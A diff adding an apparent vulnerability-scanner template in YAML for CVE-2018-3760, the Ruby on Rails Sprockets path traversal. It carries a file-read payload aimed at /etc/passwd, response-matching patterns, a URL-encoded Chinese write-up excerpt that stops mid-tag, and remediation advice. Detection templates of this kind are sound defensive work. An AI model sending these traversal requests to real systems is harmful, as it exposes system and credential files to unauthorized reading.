@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-3657'
+Name: '（CVE-2018-3760）Ruby On Rails 任意文件读取漏洞'
+CVEId: 'CVE-2018-3760'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/assets/foo.js'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/assets/file:%2f%2f/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2018-3760）Ruby On Rails 任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="9459ee5f96240256a6fe57d25ff059ad" id="uPCa7"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="6af2d9797c828141cd8fea945ba70d5f"%3ERuby On Rails在开发环境下使用Sprockets作为静态文件服务器，Ruby On Rails是著名的Ruby Web开发框架，Sprockets是编译及存储静态资源文件的Ruby库。%3C/p%3E%3Cp data-lake-id="cb509c7eeb565fd3e6acaaa5bfe6ceb7"%3E在3.7.1及之前的版本中，存在一处因为二次解码导致的路径穿越中断，攻击者可以利用%3Ccode%3E%2e%2e/%3C/code%3E来跨越到根目录，读取或执行目标服务器上任意文件。%3C/p%3E%3Ch2 data-lake-id="66b9da5251628e89d9fbeffd387d6d0e" id="qlFR1"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="576f0e3ef12aeedda401fb89df4a656d"%3E4.0.0.beta7及更低版本3.7.1及更低版本2.12.4及更低版本%3C/p%3E%3Ch2 data-lake-id="b9e24cfdfcaa01337d1cb3cdba934e1c" id="Z3iGl"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="70ebc3f15c4ab8238845f9b9dc6af326" id="yydZW"%3E漏洞分析%3C/h3%3E%3Cp data-lake-id="8257e0dde047117095c35c25e0b6f2ab"%3E漏洞原理问题出在%3Ccode%3Esprockets%3C/code%3E，它用来检查 JavaScript 文件的相互依赖关系，用以优化网页中引入的js文件，以避免加载不必要的js文件。当访问如%3Ccode%3E%3Ca href="http://www.0-sec.org:3000/assets/foo.js" target="_blank"%3Ehttp://www.0-sec.org:3000/assets/foo.js%3C/a%3E%3C/code%3E时，会进入%3Ccod
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-1445）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=101445
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2018-3760）Ruby On Rails 任意文件读取漏洞
+    Description: |
+      【语料描述】（CVE-2018-3760）Ruby On Rails 任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="9459ee5f96240256a6fe57d25ff059ad" id="uPCa7"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="6af2d9797c828141cd8fea945ba70d5f"%3ERuby On Rails在开发环境下使用Sprockets作为静态文件服务器，Ruby On Rails是著名的Ruby Web开发框架，Sprockets是编译及存储静态资源文件的Ruby库。%3C/p%3E%3Cp data-lake-id="cb509c7eeb565fd3e6acaaa5bfe6ceb7"%3E在3.7.1及之前的版本中，存在一处因为二次解码导致的路径穿越中断，攻击者可以利用%3Ccode%3E%2e%2e/%3C/code%3E来跨越到根目录，读取或执行目标服务器上任意文件。%3C/p%3E%3Ch2 data-lake-id="66b9da5251628e89d9fbeffd387d6d0e" id="qlFR1"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="576f0e3ef12aeedda401fb89df4a656d"%3E4.0.0.beta7及更低版本3.7.1及更低版本2.12.4及更低版本%3C/p%3E%3Ch2 data-lake-id="b9e24cfdfcaa01337d1cb3cdba934e1c" id="Z3iGl"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="70ebc3f15c4ab8238845f9b9dc6af326" id="yydZW"%3E漏洞分析%3C/h3%3E%3Cp data-lake-id="8257e0dde047117095c35c25e0b6f2ab"%3E漏洞原理问题出在%3Ccode%3Esprockets%3C/code%3E，它用来检查 JavaScript 文件的相互依赖关系，用以优化网页中引入的js文件，以避免加载不必要的js文件。当访问如%3Ccode%3E%3Ca href="http://www.0-sec.org:3000/assets/foo.js" target="_blank"%3Ehttp://www.0-sec.org:3000/assets/foo.js%3C/a%3E%3C/code%3E时，会进入%3Ccod
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-1445）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-1445)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-1445). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
